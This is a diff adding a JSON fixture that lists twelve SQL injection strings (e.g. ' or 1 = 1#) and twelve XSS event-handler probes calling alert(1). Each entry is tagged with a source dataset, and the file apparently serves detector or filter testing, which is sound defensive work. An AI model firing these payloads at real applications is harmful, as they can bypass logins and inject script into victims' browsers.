@@ -1,0 +1,102 @@
+{
+    "sqli": [
+        {
+            "source": "SQLInjection_XSS_MixDataset.1.0.0",
+            "payload": "admin' or 1 = 1#"
+        },
+        {
+            "source": "SQLInjection_XSS_MixDataset.1.0.0",
+            "payload": "or 1 = 1 or \"\" ="
+        },
+        {
+            "source": "SQLInjection_XSS_MixDataset.1.0.0",
+            "payload": "admin\" or 1 = 1#"
+        },
+        {
+            "source": "SQLInjection_XSS_MixDataset.1.0.0",
+            "payload": "\" or 0 = 0 --"
+        },
+        {
+            "source": "SQLInjection_XSS_MixDataset.1.0.0",
+            "payload": "or 0 = 0 #\""
+        },
+        {
+            "source": "SQLInjection_XSS_MixDataset.1.0.0",
+            "payload": "\"a\"\" or 1 = 1--\""
+        },
+        {
+            "source": "SQLInjection_XSS_CommandInjection_MixDataset.1.0.0",
+            "payload": "or 1 = 1 or '' = '"
+        },
+        {
+            "source": "SQLInjection_XSS_CommandInjection_MixDataset.1.0.0",
+            "payload": "' or 1 = 1 or '' = '"
+        },
+        {
+            "source": "SQLInjection_XSS_CommandInjection_MixDataset.1.0.0",
+            "payload": "admin' or 1 = 1/*"
+        },
+        {
+            "source": "SQLInjection_XSS_CommandInjection_MixDataset.1.0.0",
+            "payload": "admin\" or 1 = 1"
+        },
+        {
+            "source": "SQLInjection_XSS_CommandInjection_MixDataset.1.0.0",
+            "payload": "hi or 1 = 1 --\""
+        },
+        {
+            "source": "SQLInjection_XSS_CommandInjection_MixDataset.1.0.0",
+            "payload": "' or 1 = 1 /*"
+        }
+    ],
+    "xss": [
+        {
+            "source": "SQLInjection_XSS_MixDataset.1.0.0",
+            "payload": "<tt onmouseover=\"alert(1)\">test</tt>"
+        },
+        {
+            "source": "SQLInjection_XSS_MixDataset.1.0.0",
+            "payload": "<a onblur=alert(1) tabindex=1 id=x></a><input autofocus>"
+        },
+        {
+            "source": "SQLInjection_XSS_MixDataset.1.0.0",
+            "payload": "<col draggable=\"true\" ondragenter=\"alert(1)\">test</col>"
+        },
+        {
+            "source": "SQLInjection_XSS_MixDataset.1.0.0",
+            "payload": "<caption onpointerdown=alert(1)>XSS</caption>"
+        },
+        {
+            "source": "SQLInjection_XSS_MixDataset.1.0.0",
+            "payload": "<caption id=x tabindex=1 ondeactivate=alert(1)></caption><input id=y autofocus>"
+        },
+        {
+            "source": "SQLInjection_XSS_MixDataset.1.0.0",
+            "payload": "<style onmouseleave=\"alert(1)\">test</style>"
+        },
+        {
+            "source": "SQLInjection_XSS_CommandInjection_MixDataset.1.0.0",
+            "payload": "<svg><meta onload=alert(1)></meta>"
+        },
+        {
+            "source": "SQLInjection_XSS_CommandInjection_MixDataset.1.0.0",
+            "payload": "<figcaption onpointerleave=alert(1)>XSS</figcaption>"
+        },
+        {
+            "source": "SQLInjection_XSS_CommandInjection_MixDataset.1.0.0",
+            "payload": "<datalist id=x tabindex=1 onfocusin=alert(1)></datalist>"
+        },
+        {
+            "source": "SQLInjection_XSS_CommandInjection_MixDataset.1.0.0",
+            "payload": "<input type=image src=1 onerror=alert(1)>"
+        },
+        {
+            "source": "SQLInjection_XSS_CommandInjection_MixDataset.1.0.0",
+            "payload": "<strong ondblclick=\"alert(1)\">test</strong>"
+        },
+        {
+            "source": "SQLInjection_XSS_CommandInjection_MixDataset.1.0.0",
+            "payload": "<div draggable=\"true\" contenteditable>drag me</div><input ondragover=alert(1) contenteditable>drop here</input>"
+        }
+    ]
+}
